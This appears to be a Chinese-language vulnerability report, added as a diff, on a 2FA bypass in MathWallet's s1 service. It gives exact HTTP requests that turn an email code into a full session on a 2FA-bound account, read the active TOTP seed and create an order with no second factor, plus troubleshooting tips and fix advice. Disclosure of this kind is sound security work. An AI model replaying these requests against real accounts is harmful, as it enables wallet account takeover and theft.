@@ -1,0 +1,159 @@
+# MathWallet s1 /apiUser/userReg：邮箱验证码登录绕过已绑定 Google 2FA
+
+## 结论
+
+`POST /index.php?v=2.0`（`X-Rewrite-URL: /apiUser/userReg`）只校验两个字段：
+`account`（邮箱）与 `verify`（该邮箱收到的 6 位验证码）。
+对**已绑定 Google Authenticator 的账号**同样直接签发完整会话
+（`data.userData.googleAuthStatus === true`），全程不要求 password、TOTP 或 pin。
+
+由此 2FA 在三层全部不生效：
+
+| 层 | 现象 | 判据 |
+|---|---|---|
+| 会话签发 | 邮箱码即出 accessToken + PHPSESSID | 响应 `googleAuthStatus:true` 且无二次因子挑战 |
+| 读授权 | 新会话读 `/apiVpos/mine` 与既有合法会话逐字节一致 | 两路响应 sha256 相同 |
+| 动作授权 | 新会话建单被接受，未提交 TOTP/pin | `200 {"success":true,...,"orderID":...}` |
+
+额外放大：同一新会话可经 `/apiSecurity/googleAuthBind` 直接读出**活跃 TOTP 种子**，
+第二因子可被离线复算（详见同库 id 893 条目的 TOTP 复算与负控）。
+
+即：任何能读到该邮箱的人（邮箱被接管、邮箱弱口令、自动转发、邮件网关留存）
+都可以**完整绕过 2FA 接管账号**，而不只是"拿到一个只读会话"。
+
+## 前置条件
+
+1. 一个已在 s1 注册、且已绑定 Google 2FA 的**自控**账号及其邮箱；
+2. 能收到该邮箱的邮件（一次性邮箱亦可，`api.mail.tm` 这类足够）；
+3. 能通过 `/apiTools/generateEmailCode` 的 reCAPTCHA v2 人机校验（拿到发码 token）。
+4. 无需原口令、无需原 TOTP、无需 pin、无需受害者浏览器。
+
+## 请求原文
+
+### Step 0：发码
+
+```http
+POST /index.php?v=1.1&lang=en HTTP/1.1
+Host: s1.mathwallet.org
+X-Rewrite-URL: /apiTools/generateEmailCode
+Content-Type: application/x-www-form-urlencoded
+
+email=<ACCOUNT_EMAIL>&humanCheckMode=google&humanCheckParams={"recaptcha_code":"<token>"}
+```
+
+→ `200 {"success":true,...}`，验证码投递到该邮箱。
+
+### Step 1：邮箱码登录（核心）
+
+```http
+POST /index.php?v=2.0&lang=en HTTP/1.1
+Host: s1.mathwallet.org
+X-Rewrite-URL: /apiUser/userReg
+Content-Type: application/x-www-form-urlencoded
+
+account=<ACCOUNT_EMAIL>&verify=<6位验证码>
+```
+
+→
+
+```json
+{"success":true,"data":{
+  "accessToken":"<REDACTED>",
+  "sessionID":"<REDACTED>",
+  "userData":{"ID":"<uid>","uID":"<uID>","email":"<ACCOUNT_EMAIL>",
+              "publicKey":"<wallet address>","googleAuthStatus":true}
+}}
+```
+
+**判据**：body 里没有 password / TOTP / pin 字段，且 `googleAuthStatus=true`，
+服务端也没有返回任何"需要二次验证"的分支 —— 2FA 不门控会话签发。
+
+### Step 2：鉴权等价性（读）
+
+```http
+GET /index.php?v=1.0&lang=en HTTP/1.1
+Host: s1.mathwallet.org
+X-Rewrite-URL: /apiVpos/mine
+Cookie: PHPSESSID=<sessionID>
+```
+
+→ `200`，`1350B`，sha256 `cb38fb7cb0034486…`，
+`account.address=<wallet address>`、`invite_code=<uID>`，
+与该账号**既有合法会话**读到的响应逐字节一致。
+
+判据必须做 sha256 比对：只比"有没有数据"会把匿名可读的池数据误判成已登录。
+
+### Step 3：读活跃 TOTP 种子（第二因子完全旁路）
+
+```http
+POST /index.php/apiSecurity/googleAuthBind/x.php?v=1.0&lang=en HTTP/1.1
+Host: s1.mathwallet.org
+X-Rewrite-URL: /apiSecurity/googleAuthBind
+Cookie: PHPSESSID=<sessionID>
+Content-Length: 0
+```
+
+→ `200 {"success":true,"data":{"secret":"<REDACTED 16位大写Base32>"},"message":""}`
+
+该 secret 与账号当前生效绑定的种子一致（可用 TOTP(HMAC-SHA1,30s,6位) 本地复算，
+再 `POST code=<6位码>` 回提要 `{"success":true}`；`code=000000` 应回 `验证失败`）。
+完整复算步骤与逐账号核对见同库条目 `mathwallet-s1-googleauthbind-session-2fa-seed-disclosure`（id 893）。
+
+### Step 4：写动作被接受（未提交任何二次因子）
+
+```http
+POST /index.php?cancel=1&v=1.0&lang=en HTTP/1.1
+Host: s1.mathwallet.org
+X-Rewrite-URL: /apiOrder/createUserTokenOrder
+Content-Type: application/json;charset=UTF-8
+Cookie: PHPSESSID=<sessionID>
+
+{"channel":"m_vpos","itemType":"vpos","toProject":"VposPool","tokenID":"<tokenID>","tokenAddress":"<0x…>","fromAddress":"<wallet address>","items":[{"vposID":10,"amount":"5000000000000000000","type":0}],"orderType":"UserTokenOrder"}
+```
+
+→ `200 {"success":true,"data":{"order":{"orderType":"UserTokenOrder","orderID":"<id>","orderNo":"<hex>"}}}`
+**判据**：请求里没有 TOTP / pin，服务端仍接受建单。
+
+### Step 5：边界确认（防止误读成"余额被改"）
+
+写后回读 `/apiVpos/mine` 仍为同一 sha256（`userMath` / `userMathPower` / `userInvitePower` 全 `"0"`，
+pool10 `total=confirmOrderTotal=0`），`/apiVpos/mineTransaction?ID=10` 亦未变。
+→ 本条是**未授权动作被接受**（可下单），不是余额篡改。
+
+## 判据汇总
+
+| 观察 | 含义 |
+|---|---|
+| 仅 `account`+`verify` → 200 且下发 accessToken/sessionID | 邮箱码即会话 |
+| 响应 `googleAuthStatus:true` 且无二次因子挑战 | 2FA 不门控签发（核心） |
+| 新会话 `/apiVpos/mine` 与既有会话 sha256 相同 | 读授权等同合法会话 |
+| 新会话空 body 读 `googleAuthBind` 出 secret | 2FA 种子可被新会话直接取走 |
+| 新会话建单 200 且请求无 TOTP/pin | 动作授权不门控 |
+| 写后读回不变 | 仅建单，未动资金 |
+
+## 失败时的常见原因
+
+- `verify` 已过期/已使用（一次性），重新走 Step 0；
+- reCAPTCHA v2 未过 → 拿不到 `<token>`，Step 0 直接失败；
+- 空 POST 未显式带 `Content-Length: 0`，被中间件改写成 GET（Step 3 最常见）；
+- 路由不对：s1 支持 `X-Rewrite-URL` 与 `/index.php/<module>/<action>/<x>.php` 两种形态，
+  只改路径不加头或反之都可能 404；
+- 出口/DNS 问题：本环境 DNS 有污染，直连失败时用 `--resolve` 固定源站并保留 Host/SNI，
+  或走平台代理；落到代理页会表现为"格式完全不对"的假阴性；
+- 用 `googleAuthStatus=false` 的账号做验证 → 证明力不足，必须用已绑定 2FA 的账号。
+
+## 影响
+
+- 2FA 对会话签发、数据读取、业务动作三层全部失效，第二因子形同虚设；
+- 叠加 TOTP 种子可读，攻击者可长期离线复算验证码；
+- 邮箱即账号：邮箱侧任何失陷（接管/弱口令/转发规则/日志留存）直接升级为钱包账号完全接管；
+- 与同库会话固定/反射注入类条目组合时，攻击面进一步扩大。
+
+## 修复建议
+
+1. `/apiUser/userReg` 在账号 `googleAuthStatus=true` 时必须要求 TOTP 或独立二次因子，
+   不能只凭邮箱验证码签发完整会话；或只签发"仅可走 2FA 验证"的受限临时令牌。
+2. 会话签发后、敏感读（`googleAuthBind`）与写（`createUserTokenOrder` 等）都要独立校验
+   二次因子或会话安全等级，而不是只看"有会话"。
+3. 已绑定状态严禁再下发 TOTP secret。
+4. 邮箱验证码增加绑定设备/风控、限速与使用后立即失效；登录后轮换 session id。
